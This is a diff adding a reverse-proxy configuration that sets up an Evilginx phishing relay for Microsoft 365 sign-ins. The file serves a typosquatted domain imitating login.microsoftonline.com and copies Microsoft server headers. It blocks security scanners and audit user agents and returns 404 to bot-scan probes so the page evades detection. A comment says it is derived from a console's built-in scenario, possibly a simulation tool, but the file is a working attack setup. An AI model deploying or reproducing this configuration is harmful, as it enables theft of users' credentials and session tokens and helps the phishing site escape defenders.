@@ -1,0 +1,73 @@
+# Evilginx · Microsoft 365 relay.
+# Re-expressed from the console's built-in scenario on the real kcaddy.yaml schema.
+# All hosts, domains and header values are taken from the built-in; none invented.
+helpers:
+  reverse_proxy:
+    evilginx_o365_relay:
+      uri: http://127.0.0.1:8444
+      transport:
+        mode: http
+        tls_insecure_skip_verify: true
+        tls_server_name: login.microsoftonline.com
+      header_up:
+        set:
+          - "X-Forwarded-Proto: https"
+          - "X-Forwarded-Host: login.microsoftonline.com"
+        strip:
+          - Cookie
+      header_down:
+        set:
+          - "Server: Microsoft-IIS/10.0"
+          - "X-Frame-Options: DENY"
+  headers:
+    o365_mimic_headers:
+      set:
+        - "Server: Microsoft-IIS/10.0"
+        - "X-Powered-By: ASP.NET"
+        - "Strict-Transport-Security: max-age=31536000"
+      strip:
+        - Via
+      defer: true
+  filters:
+    block_scanners_o365:
+      type: blacklist
+      kind: ua
+      list:
+        - python-requests
+        - curl
+        - MicrosoftPreview
+        - OutlookAudit
+  matchers:
+    o365_lure_paths:
+      - path: /common/oauth2/*
+      - path: /login.srf*
+      - path: /common/login*
+    o365_bot_honeypot:
+      - header:
+          X-MS-Bot-Scan: "1"
+sites:
+  - domains:
+      - login-microsftonline.secure-portal.io
+    sitename: login_o365_relay
+    group: phishlet_o365
+    enable: true
+    tls: internal
+    reverse_proxy_template: evilginx_o365_relay
+    headers_template: o365_mimic_headers
+    filters_templates:
+      - block_scanners_o365
+    matchers_templates:
+      - o365_lure_paths
+    log:
+      auto: true
+    handle:
+      - mode: none
+        matcher: /common/oauth2/*
+        reverse_proxy_template: evilginx_o365_relay
+      - mode: none
+        matcher: "@o365_bot_honeypot"
+        matchers_templates:
+          - o365_bot_honeypot
+        respond:
+          body: Not Found
+          code: 404
